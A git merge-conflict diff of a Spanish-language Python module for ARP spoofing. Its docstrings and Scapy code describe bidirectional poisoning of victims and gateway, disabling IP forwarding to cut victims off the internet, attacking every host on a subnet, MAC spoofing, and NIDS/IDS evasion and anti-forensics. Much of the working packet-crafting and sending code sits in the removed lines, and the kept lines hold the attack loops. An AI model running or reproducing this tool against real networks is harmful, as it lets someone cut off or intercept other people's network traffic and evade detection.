@@ -1,5 +1,4 @@
 """
-<<<<<<< HEAD
 Módulo ARP - Spoofing bidireccional (víctima + gateway) con Blindaje Local Nativo,
 Dual-Vector Poisoning, Modo Blackhole Dinámico LAA, Supresión IPv6, Evasión NIDS/IDS
 y Anti-Forense Integral (según especificación de seguridad arp.docx).
@@ -42,47 +41,6 @@ Mejoras de efectividad, evasión y anti-forense implementadas:
      Registro de manejadores atexit, signal (SIGINT/SIGTERM) y Windows SetConsoleCtrlHandler
      para garantizar la restauración completa de la red y desactivación de blindaje incluso
      ante cierres forzados o abruptos del proceso.
-=======
-Módulo ARP - Spoofing bidireccional (víctima + gateway)
-
-Objetivos admitidos:
-  • IP fija       (ej. 192.168.1.50)
-  • MAC de hardware (ej. AA:BB:CC:DD:EE:FF) — si la IP cambia (DHCP),
-    se re-escanea la red en capa 2 y se sigue a la misma MAC.
-    Pipeline de búsqueda: caché ARP → unicast → scan completo.
-  • Hostname      (ej. iPhone.local) — se resuelve vía
-    mDNS / NetBIOS / LLMNR en paralelo y se re-resuelve periódicamente.
-
-Modos de ataque:
-  • Single-target:  un solo objetivo (IP, MAC o hostname).
-  • Multi-target:   múltiples objetivos simultáneamente (round-robin).
-                    Acepta lista de IPs/MACs o "*" para toda la subred.
-
-Mejoras del seguimiento dinámico:
-  • Backoff adaptativo: escanea rápido cuando el objetivo acaba de
-    cambiar de IP, y más lento cuando lleva rato estable.
-  • Pipeline de 3 fases para MAC: caché → unicast → scan.
-  • Detección de objetivo offline/online con notificaciones claras.
-  • Información del fabricante (OUI) en la salida.
-  • DHCP Sniffer pasivo: detecta cambios de IP instantáneamente
-    escuchando paquetes DHCP ACK en la red.
-
-Corte total de internet (mejoras v2):
-  • Ataque BIDIRECCIONAL: se envenena tanto a la víctima como al
-    gateway. La víctima envía su tráfico a nuestra MAC (no llega al
-    gateway) y el gateway envía las respuestas a nuestra MAC (no
-    llegan a la víctima). Resultado: corte TOTAL de internet.
-  • IP forwarding desactivado: nos aseguramos de que nuestro equipo
-    NO reenvíe tráfico entre víctima y gateway.
-  • Ráfaga agresiva tras renovación DHCP: cuando la víctima obtiene
-    IP nueva, envenenamos inmediatamente ambas direcciones.
-  • Monitor reactivo bidireccional: vigila ARP requests de la víctima
-    Y del gateway, re-envenenando ambos instantáneamente.
-
-Opciones avanzadas:
-  • Gratuitous ARP (GARP): broadcast que envenena toda la subred.
-  • Verificación de efectividad: comprueba si la víctima sigue activa.
->>>>>>> dea7042ecbd12bc4a834de86457ffd46b262f3fe
 """
 
 import time
@@ -90,7 +48,6 @@ import random
 import threading
 import subprocess
 import sys
-<<<<<<< HEAD
 import os
 import socket
 import struct
@@ -98,8 +55,6 @@ import ctypes
 import atexit
 import signal
 
-=======
->>>>>>> dea7042ecbd12bc4a834de86457ffd46b262f3fe
 from modulos.network_core import _obtener_mac, _mac_aleatoria, _scan_rango, _mac_propia
 from modulos.discovery import (
     clasificar_objetivo, _resolver_objetivo, _buscar_ip_por_mac,
@@ -117,7 +72,6 @@ _INTERVALO_MAX = 45      # Segundos máximos (objetivo estable mucho tiempo)
 _INTERVALO_OFFLINE = 10  # Segundos entre reintentos cuando el objetivo está offline
 
 # ── Intervalos de verificación y GARP ─────────────────────────────────
-<<<<<<< HEAD
 _VERIFICAR_CADA = 10     # Cada cuántos ciclos verificar efectividad
 _GARP_CADA = 5           # Cada cuántos ciclos enviar GARP dirigido
 
@@ -585,84 +539,6 @@ class ARPModule:
     def _check_scapy(self, write_callback) -> bool:
         """Verifica disponibilidad de Scapy bajo demanda."""
         if not hasattr(self, '_scapy_available') or self._scapy_available is None:
-=======
-_VERIFICAR_CADA = 10     # Cada cuántos paquetes verificar efectividad
-_GARP_CADA = 5           # Cada cuántos paquetes enviar GARP broadcast
-
-
-class ARPModule:
-    """Módulo de ARP Spoofing con corte total de internet."""
-
-    def __init__(self, logger_engine):
-        self.logger = logger_engine
-        self._ip_fwd_original = None  # Estado original del IP forwarding
-
-    # ── Control de IP Forwarding ──────────────────────────────────────
-    def _disable_ip_forwarding(self, write_callback):
-        """Desactiva IP forwarding en Windows para no reenviar tráfico.
-
-        Si nuestro equipo tiene IP forwarding activado, los paquetes
-        de la víctima que llegan a nosotros serían reenviados al
-        gateway real, permitiendo que la víctima mantenga internet.
-        Desactivamos esto para asegurar un corte TOTAL.
-        """
-        if sys.platform != "win32":
-            return
-
-        try:
-            # Guardar estado actual
-            result = subprocess.run(
-                ["powershell", "-Command",
-                 "(Get-NetIPInterface | Where-Object {$_.Forwarding -eq 'Enabled'}).ifIndex"],
-                capture_output=True, text=True, timeout=5,
-                creationflags=0x08000000
-            )
-            self._ip_fwd_original = result.stdout.strip()
-
-            # Desactivar forwarding en todas las interfaces
-            subprocess.run(
-                ["powershell", "-Command",
-                 "Get-NetIPInterface | Set-NetIPInterface -Forwarding Disabled"],
-                capture_output=True, timeout=5,
-                creationflags=0x08000000
-            )
-            write_callback("  🔒 IP Forwarding desactivado (corte total)\n")
-        except Exception:
-            # No es crítico si falla — en la mayoría de PCs ya está desactivado
-            pass
-
-    def _restore_ip_forwarding(self, write_callback):
-        """Restaura IP forwarding al estado original."""
-        if sys.platform != "win32" or not self._ip_fwd_original:
-            return
-
-        try:
-            for ifindex in self._ip_fwd_original.split('\n'):
-                ifindex = ifindex.strip()
-                if ifindex:
-                    subprocess.run(
-                        ["powershell", "-Command",
-                         f"Set-NetIPInterface -InterfaceIndex {ifindex} -Forwarding Enabled"],
-                        capture_output=True, timeout=5,
-                        creationflags=0x08000000
-                    )
-            write_callback("  🔓 IP Forwarding restaurado\n")
-        except Exception:
-            pass
-        self._ip_fwd_original = None
-
-    def start_attack(self, objetivo, gateway, interval_base, stealth, jitter,
-                     oui, seguimiento, write_callback, stop_callback, garp=False):
-        """Inicia el ataque de ARP spoofing (single-target).
-
-        Args:
-            objetivo: IP, MAC de hardware o hostname del objetivo.
-            seguimiento: si True, re-resuelve periódicamente el
-                         objetivo para seguirlo si cambia de IP.
-            garp: si True, envía Gratuitous ARP cada N iteraciones.
-        """
-        if not hasattr(self, '_scapy_available'):
->>>>>>> dea7042ecbd12bc4a834de86457ffd46b262f3fe
             try:
                 from scapy.all import Ether, ARP, sendp, sniff
                 self._scapy_available = True
@@ -670,7 +546,6 @@ class ARPModule:
                 self._scapy_available = False
                 write_callback("✗ Scapy no disponible.\n")
                 return False
-<<<<<<< HEAD
         return bool(self._scapy_available)
 
     def _begin_session(self, volatil: bool):
@@ -1447,65 +1322,6 @@ class ARPModule:
 
     def diagnosticar(self, objetivo, write_callback, done_callback=None):
         """Pre-resuelve un objetivo (IP/MAC/hostname) sin atacar."""
-=======
-
-        if not self._scapy_available:
-            return False
-
-        _estado["arp"].set()
-        threading.Thread(
-            target=self._arp_loop,
-            args=(objetivo, gateway, interval_base, stealth, jitter,
-                  oui, seguimiento, write_callback, stop_callback, garp),
-            daemon=True
-        ).start()
-        return True
-
-    # ── Multi-target ─────────────────────────────────────────────────
-    def start_multi_attack(self, targets_list, gateway, interval_base,
-                           stealth, jitter, oui, write_callback,
-                           stop_callback, garp=False):
-        """Inicia ataque ARP a múltiples objetivos simultáneamente.
-
-        Args:
-            targets_list: lista de IPs/MACs/hostnames, o "*" para
-                          toda la subred (excluye gateway y propia IP).
-            garp: si True, envía Gratuitous ARP broadcast periódicamente.
-        """
-        if not hasattr(self, '_scapy_available'):
-            try:
-                from scapy.all import Ether, ARP, sendp, sniff
-                self._scapy_available = True
-            except ImportError:
-                self._scapy_available = False
-                write_callback("✗ Scapy no disponible.\n")
-                return False
-
-        if not self._scapy_available:
-            return False
-
-        _estado["arp"].set()
-        threading.Thread(
-            target=self._multi_arp_loop,
-            args=(targets_list, gateway, interval_base, stealth, jitter,
-                  oui, write_callback, stop_callback, garp),
-            daemon=True
-        ).start()
-        return True
-
-    def stop_attack(self, write_callback):
-        """Detiene el ataque de ARP spoofing."""
-        _estado["arp"].clear()
-        write_callback("● Deteniendo y restaurando ARP...\n")
-        self.logger.log("[ARP] Ataque detenido.", "warn")
-
-    def diagnosticar(self, objetivo, write_callback, done_callback=None):
-        """Pre-resuelve un objetivo (IP/MAC/hostname) sin atacar.
-
-        Muestra en la salida el modo detectado, la IP actual, la MAC,
-        el método de resolución y el fabricante. Se ejecuta en un hilo propio.
-        """
->>>>>>> dea7042ecbd12bc4a834de86457ffd46b262f3fe
         def _run():
             write_callback(f"» Resolviendo objetivo '{objetivo}'...\n")
             write_callback("─" * 48 + "\n")
@@ -1532,12 +1348,7 @@ class ARPModule:
                 else:
                     write_callback(f"  Pipeline: caché ARP → unicast → scan L2\n")
                     write_callback(f"  ⚠ Ningún método localizó la MAC.\n")
-<<<<<<< HEAD
                     write_callback(f"    ¿Dispositivo apagado, fuera de rango o con aleatorización MAC activa?\n")
-=======
-                    write_callback(f"    ¿Dispositivo apagado, fuera de rango o\n")
-                    write_callback(f"    con aleatorización MAC activa?\n")
->>>>>>> dea7042ecbd12bc4a834de86457ffd46b262f3fe
             else:
                 ip, metodo = _resolver_hostname(objetivo)
                 write_callback(f"  Modo:       Hostname (mDNS / NetBIOS / LLMNR)\n")
@@ -1552,17 +1363,12 @@ class ARPModule:
                 else:
                     write_callback(f"  Protocolos: mDNS + NetBIOS + LLMNR (paralelo)\n")
                     write_callback(f"  ⚠ No respondió a ningún protocolo.\n")
-<<<<<<< HEAD
-=======
-                    write_callback(f"    ¿Nombre correcto? ¿Misma subred?\n")
->>>>>>> dea7042ecbd12bc4a834de86457ffd46b262f3fe
             write_callback("─" * 48 + "\n")
             if done_callback:
                 done_callback()
 
         threading.Thread(target=_run, daemon=True).start()
 
-<<<<<<< HEAD
     # ── Loop principal (Single-Target) ────────────────────────────────
     def _arp_loop(self, objetivo, gateway, interval_base, stealth, jitter,
                   oui, seguimiento, write_callback, stop_callback, garp=False,
@@ -1590,54 +1396,12 @@ class ARPModule:
         mac_src, modo_mac_txt = self._resolver_mac_src(oui, active_iface)
 
         # 4. Resolver objetivo (IP / MAC / hostname)
-=======
-    # ── Loop principal (single-target) ───────────────────────────────
-    def _arp_loop(self, objetivo, gateway, interval_base, stealth, jitter,
-                  oui, seguimiento, write_callback, stop_callback, garp=False):
-        """Loop principal del ataque ARP.
-
-        Técnica BIDIRECCIONAL (corte total):
-          1. Se envenena a la VÍCTIMA → le decimos que el gateway
-             está en nuestra MAC. La víctima envía su tráfico a
-             nosotros → nosotros lo descartamos.
-          2. Se envenena al GATEWAY → le decimos que la víctima
-             está en nuestra MAC. El gateway envía las respuestas
-             a nosotros → nosotros las descartamos.
-          3. IP forwarding desactivado → no reenviamos nada.
-
-          Resultado: la víctima NO puede enviar ni recibir NADA.
-          Internet cortado COMPLETAMENTE en ambas direcciones.
-        """
-        try:
-            from scapy.all import Ether, ARP, sendp
-        except ImportError:
-            return
-
-        # Desactivar IP forwarding para corte total
-        self._disable_ip_forwarding(write_callback)
-
-        # Elegir MAC de ataque — SIEMPRE explícita, nunca None
-        # Cuando es None, Scapy auto-rellena pero en Windows/Npcap puede
-        # haber inconsistencias entre Ether.src y ARP.hwsrc.
-        if oui != "ninguno":
-            mac_src = _mac_aleatoria(oui)
-        else:
-            # Obtener la MAC real que Scapy usará en la interfaz activa
-            try:
-                from scapy.all import get_if_hwaddr, conf
-                mac_src = get_if_hwaddr(conf.iface)
-            except Exception:
-                mac_src = _mac_propia()
-
-        # ── Resolver objetivo (IP / MAC / hostname) ──────────────────
->>>>>>> dea7042ecbd12bc4a834de86457ffd46b262f3fe
         write_callback("» Resolviendo objetivo...\n")
         info = _resolver_objetivo(objetivo)
         if not info or not info["ip"] or not info["mac"]:
             modo_txt = {"ip": "IP", "mac": "MAC", "host": "hostname"}.get(
                 info["modo"] if info else None, "objetivo")
             write_callback(f"✗ No se pudo resolver el {modo_txt} '{objetivo}'.\n")
-<<<<<<< HEAD
             self.logger.log(f"[ARP] Error: sin resolución para {objetivo}", "err")
             self._restore_ip_forwarding(write_callback)
             if self._is_current_session(session_id):
@@ -1656,28 +1420,6 @@ class ARPModule:
         entorno_gestionado = self._verificar_defensas_red(active_iface, gateway, write_callback)
 
         # Estado compartido
-=======
-            if info and info["modo"] == "mac":
-                write_callback("  Pipeline: caché ARP → unicast → scan L2\n"
-                               "  La MAC no respondió en ninguna fase.\n"
-                               "  ¿Dispositivo apagado, fuera de rango o\n"
-                               "  con aleatorización MAC activa?\n")
-            elif info and info["modo"] == "host":
-                write_callback("  Protocolos: mDNS + NetBIOS + LLMNR (paralelo)\n"
-                               "  No respondió a ningún protocolo.\n"
-                               "  ¿Nombre correcto? ¿Misma subred?\n")
-            else:
-                write_callback("  ¿Npcap? ¿IP activa?\n")
-            self.logger.log(f"[ARP] Error: sin resolución para {objetivo}", "err")
-            self._restore_ip_forwarding(write_callback)
-            stop_callback()
-            return
-
-        # Guardar MAC real del gateway ANTES de empezar (para el monitor)
-        mac_gw_real = _obtener_mac(gateway)
-
-        # Estado compartido (hilo de envío + monitor + seguimiento)
->>>>>>> dea7042ecbd12bc4a834de86457ffd46b262f3fe
         fab = info.get("fabricante", _fabricante_mac(info["mac"]))
         estado = {
             "objetivo": objetivo,
@@ -1685,24 +1427,16 @@ class ARPModule:
             "ip": info["ip"],
             "mac": info["mac"],
             "fabricante": fab,
-<<<<<<< HEAD
             "online": True,
             "cambios_ip": 0,
             "ultimo_cambio": 0.0,
             "mac_gw_real": mac_gw_real,
-=======
-            "online": True,            # Visibilidad actual del objetivo
-            "cambios_ip": 0,           # Contador de cambios de IP detectados
-            "ultimo_cambio": 0.0,      # Timestamp del último cambio
-            "mac_gw_real": mac_gw_real,  # MAC legítima del gateway
->>>>>>> dea7042ecbd12bc4a834de86457ffd46b262f3fe
         }
         lock = threading.Lock()
 
         modos_txt = {
             "ip": "IP fija",
             "mac": f"MAC de hardware → {fab} (seguimiento L2)",
-<<<<<<< HEAD
             "host": "Hostname (mDNS / NetBIOS / LLMNR)",
         }
         write_callback(f"» Objeto:    {objetivo}  [{modos_txt[estado['modo']]}]\n")
@@ -1732,52 +1466,10 @@ class ARPModule:
         _register_active_session(session_tracker)
 
         try:
-=======
-            "host": f"Hostname (mDNS / NetBIOS / LLMNR)",
-        }
-        write_callback(f"» Objeto:  {objetivo}  [{modos_txt[estado['modo']]}]\n")
-        write_callback(f"» Target:  {estado['ip']}  ({estado['mac']})\n")
-        if fab != "Desconocido" and fab != "—":
-            write_callback(f"» Vendor:  {fab}\n")
-        write_callback(f"» Gateway: {gateway}  ({mac_gw_real or '?'})\n")
-        write_callback(f"» MAC src: {mac_src}  [evasión OUI: {oui}]\n")
-        if seguimiento and estado["modo"] != "ip":
-            write_callback(f"» Seguimiento dinámico: adaptativo ({_INTERVALO_MIN}-{_INTERVALO_MAX}s)\n")
-            if estado["modo"] == "mac":
-                write_callback(f"  Pipeline: caché ARP → unicast → scan L2\n")
-            else:
-                write_callback(f"  Protocolos: mDNS + NetBIOS + LLMNR (paralelo)\n")
-        write_callback(f"» Modo: BIDIRECCIONAL — víctima + gateway envenenados\n")
-        write_callback(f"» IP Forwarding: desactivado (sin reenvío de tráfico)\n")
-        if garp:
-            write_callback(f"» GARP: activado — broadcast cada {_GARP_CADA} pkts\n")
-        write_callback(f"» Resultado: víctima SIN internet TOTAL / tú CON internet\n")
-        write_callback("─" * 48 + "\n")
-        self.logger.log(f"[ARP] Iniciado BIDIRECCIONAL → {objetivo} ({estado['ip']})", "warn")
-
-        try:
-            # ── Paquete ARP víctima: le dice que el gateway está en mac_src
-            # La víctima envía todo su tráfico a nosotros → lo descartamos
-            def _construir_pkt_victima(ip_dst, mac_dst):
-                return (Ether(src=mac_src, dst=mac_dst) /
-                        ARP(pdst=ip_dst, hwdst=mac_dst,
-                            psrc=gateway, hwsrc=mac_src, op=2))
-
-            # ── Paquete ARP gateway: le dice que la víctima está en mac_src
-            # El gateway envía respuestas a nosotros → las descartamos
-            def _construir_pkt_gateway(ip_victima, mac_gw):
-                if not mac_gw:
-                    return None
-                return (Ether(src=mac_src, dst=mac_gw) /
-                        ARP(pdst=gateway, hwdst=mac_gw,
-                            psrc=ip_victima, hwsrc=mac_src, op=2))
-
->>>>>>> dea7042ecbd12bc4a834de86457ffd46b262f3fe
             # ── Seguimiento dinámico (IPs cambiantes) ──────────────────
             if seguimiento and estado["modo"] != "ip":
                 threading.Thread(
                     target=self._seguimiento_loop,
-<<<<<<< HEAD
                     args=(estado, lock, gateway, mac_src, active_iface, ipv6_kill, write_callback, stop_event),
                     daemon=True
                 ).start()
@@ -1823,52 +1515,12 @@ class ARPModule:
             # ── Bucle de envío periódico / reactivo ────────────────────
             n = 0
             while not stop_event.is_set() and _estado["arp"].is_set():
-=======
-                    args=(estado, lock, gateway, mac_src, write_callback),
-                    daemon=True
-                ).start()
-
-                # ── DHCP Sniffer pasivo (complementa al polling) ───────
-                threading.Thread(
-                    target=self._dhcp_watcher,
-                    args=(estado, lock, gateway, mac_src, write_callback),
-                    daemon=True
-                ).start()
-
-            # ── Monitor reactivo ARP BIDIRECCIONAL ────────────────────
-            threading.Thread(
-                target=self._arp_monitor,
-                args=(estado, lock, gateway, mac_src, write_callback),
-                daemon=True
-            ).start()
-
-            # ── RÁFAGA INICIAL — envenenar rápido ─────────────────────
-            # Enviar 8 paquetes seguidos en AMBAS direcciones para
-            # asegurar que la caché ARP de víctima Y gateway se
-            # envenenen ANTES de que puedan comunicarse.
-            ip_act, mac_act = estado["ip"], estado["mac"]
-            write_callback("  ⚡ Ráfaga inicial BIDIRECCIONAL (8×2 pkts)...\n")
-            for _ in range(8):
-                # Envenenar víctima
-                sendp(_construir_pkt_victima(ip_act, mac_act), verbose=0)
-                # Envenenar gateway
-                pkt_gw = _construir_pkt_gateway(ip_act, mac_gw_real)
-                if pkt_gw:
-                    sendp(pkt_gw, verbose=0)
-                time.sleep(0.04)  # 40ms entre cada par
-            write_callback("  ✔ Caché ARP envenenada (víctima + gateway)\n")
-
-            # ── Bucle de envío ARP BIDIRECCIONAL ──────────────────────
-            n = 8  # Ya enviamos 8 pares en la ráfaga
-            while _estado["arp"].is_set():
->>>>>>> dea7042ecbd12bc4a834de86457ffd46b262f3fe
                 with lock:
                     ip_act, mac_act = estado["ip"], estado["mac"]
                     online = estado["online"]
                     current_mac_gw = estado["mac_gw_real"]
 
                 if not online:
-<<<<<<< HEAD
                     if current_mac_gw:
                         pkts_g = self._pkts_envenenar_gateway(ip_act, current_mac_gw, gateway, mac_src)
                         if pkts_g:
@@ -1940,59 +1592,11 @@ class ARPModule:
                     iv = max(0.5, base + random.uniform(-base * 0.10, base * 0.10))
                 if stop_event.wait(timeout=iv):
                     break
-=======
-                    # Objetivo offline: no enviar paquetes, solo esperar
-                    # Pero seguimos envenenando al gateway para que si
-                    # la víctima vuelve, no tenga una ventana de internet
-                    if current_mac_gw:
-                        pkt_gw = _construir_pkt_gateway(ip_act, current_mac_gw)
-                        if pkt_gw:
-                            sendp(pkt_gw, verbose=0)
-                    time.sleep(2)
-                    continue
-
-                # Envenenar víctima
-                sendp(_construir_pkt_victima(ip_act, mac_act), verbose=0)
-                # Envenenar gateway
-                pkt_gw = _construir_pkt_gateway(ip_act, current_mac_gw)
-                if pkt_gw:
-                    sendp(pkt_gw, verbose=0)
-
-                n += 1
-                write_callback(f"  ↗ pkt #{n:4d} → {ip_act} (↔ bidireccional)\n")
-                self.logger.log(f"[ARP] #{n} pkts → {ip_act} (bidireccional)", "pkt")
-
-                # ── Gratuitous ARP periódico ──────────────────────────
-                if garp and n % _GARP_CADA == 0:
-                    self._enviar_garp(gateway, mac_src, write_callback)
-
-                # ── Verificar efectividad ─────────────────────────────
-                # Usamos unicast directo en vez de broadcast, para no
-                # provocar que el gateway responda con su MAC real
-                if n % _VERIFICAR_CADA == 0:
-                    ok = self._verificar_efectividad_unicast(
-                        ip_act, mac_act
-                    )
-                    if ok:
-                        write_callback("  ✔ Víctima activa — internet cortado\n")
-                    else:
-                        write_callback("  ⚠ Víctima no responde — ¿desconectada?\n")
-
-                # Intervalo con jitter
-                if stealth:
-                    iv = random.uniform(interval_base * 0.6, interval_base * 1.8)
-                elif jitter:
-                    iv = interval_base + random.uniform(-0.5, 0.5)
-                else:
-                    iv = interval_base
-                time.sleep(max(0.5, iv))
->>>>>>> dea7042ecbd12bc4a834de86457ffd46b262f3fe
 
         except Exception as e:
             write_callback(f"✗ Error: {e}\n")
             self.logger.log(f"[ARP] Error: {e}", "err")
         finally:
-<<<<<<< HEAD
             _unregister_active_session(session_tracker)
             with lock:
                 ip_final, mac_final = estado["ip"], estado["mac"]
@@ -2004,19 +1608,10 @@ class ARPModule:
             # Desactivar Blindaje ARP Local nativo
             self._desactivar_blindaje_arp(write_callback)
 
-=======
-            with lock:
-                ip_final, mac_final = estado["ip"], estado["mac"]
-            self._restore_arp(ip_final, gateway, mac_final, mac_gw_real, write_callback)
-            # Restaurar IP forwarding
-            self._restore_ip_forwarding(write_callback)
-            # Resumen de la sesión
->>>>>>> dea7042ecbd12bc4a834de86457ffd46b262f3fe
             with lock:
                 cambios = estado["cambios_ip"]
             if cambios > 0:
                 write_callback(f"📊 Cambios de IP detectados durante la sesión: {cambios}\n")
-<<<<<<< HEAD
             if self._is_current_session(session_id):
                 stop_callback()
 
@@ -2065,49 +1660,6 @@ class ARPModule:
         targets = {}
 
         if targets_list == "*":
-=======
-            stop_callback()
-
-    # ── Loop multi-target ────────────────────────────────────────────
-    def _multi_arp_loop(self, targets_list, gateway, interval_base,
-                        stealth, jitter, oui, write_callback,
-                        stop_callback, garp=False):
-        """Loop de ataque ARP a múltiples objetivos (round-robin).
-
-        Técnica BIDIRECCIONAL aplicada a N víctimas simultáneamente.
-        Si targets_list es "*", escanea la subred y ataca a todos los
-        dispositivos encontrados (excluyendo gateway y propia IP).
-        """
-        try:
-            from scapy.all import Ether, ARP, sendp
-        except ImportError:
-            return
-
-        # Desactivar IP forwarding para corte total
-        self._disable_ip_forwarding(write_callback)
-
-        # MAC de ataque — SIEMPRE explícita, nunca None
-        if oui != "ninguno":
-            mac_src = _mac_aleatoria(oui)
-        else:
-            try:
-                from scapy.all import get_if_hwaddr, conf
-                mac_src = get_if_hwaddr(conf.iface)
-            except Exception:
-                mac_src = _mac_propia()
-
-        # MAC real del gateway (para el monitor reactivo)
-        mac_gw_real = _obtener_mac(gateway)
-
-        write_callback("» Modo multi-target BIDIRECCIONAL activado\n")
-        write_callback("─" * 48 + "\n")
-
-        # ── Descubrir targets ─────────────────────────────────────────
-        targets = {}  # {ip: {"mac": ..., "fabricante": ..., "online": True}}
-
-        if targets_list == "*":
-            # Escanear toda la subred
->>>>>>> dea7042ecbd12bc4a834de86457ffd46b262f3fe
             write_callback("» Escaneando subred para descubrir dispositivos...\n")
             from modulos.discovery import _subred_local
             rango = _subred_local()
@@ -2115,11 +1667,7 @@ class ARPModule:
 
             ip_local = _cfg.IP_LOCAL
             for ip, mac in dispositivos:
-<<<<<<< HEAD
                 if ip == gateway or ip == ip_local or not _is_unicast_mac(mac):
-=======
-                if ip == gateway or ip == ip_local:
->>>>>>> dea7042ecbd12bc4a834de86457ffd46b262f3fe
                     continue
                 fab = _fabricante_mac(mac)
                 targets[ip] = {
@@ -2132,29 +1680,18 @@ class ARPModule:
                 write_callback("✗ No se encontraron dispositivos en la subred.\n")
                 self.logger.log("[ARP Multi] Sin dispositivos.", "err")
                 self._restore_ip_forwarding(write_callback)
-<<<<<<< HEAD
                 self._desactivar_blindaje_arp(write_callback)
                 if self._is_current_session(session_id):
                     stop_callback()
                 return
         else:
-=======
-                stop_callback()
-                return
-        else:
-            # Lista manual de objetivos
->>>>>>> dea7042ecbd12bc4a834de86457ffd46b262f3fe
             for obj in targets_list:
                 obj = obj.strip()
                 if not obj:
                     continue
                 write_callback(f"» Resolviendo '{obj}'...\n")
                 info = _resolver_objetivo(obj)
-<<<<<<< HEAD
                 if info and info["ip"] and info["mac"] and _is_unicast_mac(info["mac"]):
-=======
-                if info and info["ip"] and info["mac"]:
->>>>>>> dea7042ecbd12bc4a834de86457ffd46b262f3fe
                     fab = info.get("fabricante", _fabricante_mac(info["mac"]))
                     targets[info["ip"]] = {
                         "mac": info["mac"],
@@ -2163,28 +1700,17 @@ class ARPModule:
                     }
                     write_callback(f"  ✔ {info['ip']} ({info['mac']}) — {fab}\n")
                 else:
-<<<<<<< HEAD
                     write_callback(f"  ✗ No se pudo resolver o MAC no válida: '{obj}'\n")
-=======
-                    write_callback(f"  ✗ No se pudo resolver '{obj}'\n")
->>>>>>> dea7042ecbd12bc4a834de86457ffd46b262f3fe
 
             if not targets:
                 write_callback("✗ Ningún objetivo pudo resolverse.\n")
                 self.logger.log("[ARP Multi] Sin objetivos válidos.", "err")
                 self._restore_ip_forwarding(write_callback)
-<<<<<<< HEAD
                 self._desactivar_blindaje_arp(write_callback)
                 if self._is_current_session(session_id):
                     stop_callback()
                 return
 
-=======
-                stop_callback()
-                return
-
-        # ── Mostrar resumen ───────────────────────────────────────────
->>>>>>> dea7042ecbd12bc4a834de86457ffd46b262f3fe
         lock = threading.Lock()
         write_callback("─" * 48 + "\n")
         write_callback(f"» Atacando {len(targets)} dispositivo(s):\n")
@@ -2192,7 +1718,6 @@ class ARPModule:
             fab = info["fabricante"]
             fab_txt = f" — {fab}" if fab != "Desconocido" else ""
             write_callback(f"  • {ip}  ({info['mac']}){fab_txt}\n")
-<<<<<<< HEAD
         write_callback(f"» Gateway:   {gateway}  ({mac_gw_real or '?'})\n")
         write_callback(f"» Interfaz:  {win_name or active_iface} (enlace estricto)\n")
         write_callback(f"» MAC spoof: {mac_src}  [{modo_mac_txt}]\n")
@@ -2216,30 +1741,10 @@ class ARPModule:
             target=self._arp_monitor_multi,
             args=(targets, lock, gateway, mac_src, mac_gw_real,
                   active_iface, ipv6_kill, write_callback, stop_event),
-=======
-        write_callback(f"» Gateway: {gateway}  ({mac_gw_real or '?'})\n")
-        write_callback(f"» MAC src: {mac_src}  [OUI: {oui}]\n")
-        write_callback(f"» Modo: BIDIRECCIONAL round-robin (corte total)\n")
-        write_callback(f"» IP Forwarding: desactivado\n")
-        if garp:
-            write_callback(f"» GARP: activado — broadcast cada {_GARP_CADA} ciclos\n")
-        write_callback(f"» Resultado: víctimas SIN internet TOTAL / tú CON internet\n")
-        write_callback("─" * 48 + "\n")
-        self.logger.log(
-            f"[ARP Multi] Iniciado BIDIRECCIONAL → {len(targets)} víctimas", "warn"
-        )
-
-        # ── Monitor reactivo multi-target BIDIRECCIONAL ───────────────
-        threading.Thread(
-            target=self._arp_monitor_multi,
-            args=(targets, lock, gateway, mac_src, mac_gw_real,
-                  write_callback),
->>>>>>> dea7042ecbd12bc4a834de86457ffd46b262f3fe
             daemon=True
         ).start()
 
         try:
-<<<<<<< HEAD
             # ── INYECCIÓN INICIAL MULTI-TARGET ──
             write_callback(f"  ⚡ Inyección inicial Dual-Vector ({len(targets)} objetivos)...\n")
             for burst in range(3):
@@ -2268,29 +1773,6 @@ class ARPModule:
             ciclo = 0
             n_pkts = len(targets) * 4 * 3
             while not stop_event.is_set() and _estado["arp"].is_set():
-=======
-            # ── Ráfaga inicial multi-target BIDIRECCIONAL ─────────────
-            write_callback(f"  ⚡ Ráfaga inicial ({len(targets)} × 8×2 pkts)...\n")
-            for ip, info in targets.items():
-                for _ in range(8):
-                    # Envenenar víctima
-                    pkt_v = (Ether(src=mac_src, dst=info["mac"]) /
-                             ARP(pdst=ip, hwdst=info["mac"],
-                                 psrc=gateway, hwsrc=mac_src, op=2))
-                    sendp(pkt_v, verbose=0)
-                    # Envenenar gateway
-                    if mac_gw_real:
-                        pkt_g = (Ether(src=mac_src, dst=mac_gw_real) /
-                                 ARP(pdst=gateway, hwdst=mac_gw_real,
-                                     psrc=ip, hwsrc=mac_src, op=2))
-                        sendp(pkt_g, verbose=0)
-                    time.sleep(0.025)
-            write_callback("  ✔ Cachés ARP envenenadas (víctimas + gateway)\n")
-
-            n = len(targets) * 8  # Paquetes de la ráfaga
-            ciclo = 0
-            while _estado["arp"].is_set():
->>>>>>> dea7042ecbd12bc4a834de86457ffd46b262f3fe
                 ciclo += 1
 
                 with lock:
@@ -2300,7 +1782,6 @@ class ARPModule:
                     ]
 
                 if not ips_activos:
-<<<<<<< HEAD
                     if stop_event.wait(timeout=5):
                         break
                     continue
@@ -2360,75 +1841,11 @@ class ARPModule:
                     iv = max(0.5, base + random.uniform(-base * 0.10, base * 0.10))
                 if stop_event.wait(timeout=iv):
                     break
-=======
-                    # Aún así, seguir envenenando el gateway para
-                    # todas las IPs por si las víctimas vuelven
-                    if mac_gw_real:
-                        with lock:
-                            for ip, info in targets.items():
-                                pkt_g = (Ether(src=mac_src, dst=mac_gw_real) /
-                                         ARP(pdst=gateway, hwdst=mac_gw_real,
-                                             psrc=ip, hwsrc=mac_src, op=2))
-                                sendp(pkt_g, verbose=0)
-                    time.sleep(2)
-                    continue
-
-                # Round-robin BIDIRECCIONAL: envenenar víctima + gateway
-                for ip, info in ips_activos:
-                    # Envenenar víctima
-                    pkt_v = (Ether(src=mac_src, dst=info["mac"]) /
-                             ARP(pdst=ip, hwdst=info["mac"],
-                                 psrc=gateway, hwsrc=mac_src, op=2))
-                    sendp(pkt_v, verbose=0)
-                    # Envenenar gateway
-                    if mac_gw_real:
-                        pkt_g = (Ether(src=mac_src, dst=mac_gw_real) /
-                                 ARP(pdst=gateway, hwdst=mac_gw_real,
-                                     psrc=ip, hwsrc=mac_src, op=2))
-                        sendp(pkt_g, verbose=0)
-                    n += 1
-
-                write_callback(
-                    f"  ↗ ciclo #{ciclo:4d} → {len(ips_activos)} víctimas "
-                    f"({n} pkts total) ↔ bidireccional\n"
-                )
-                self.logger.log(
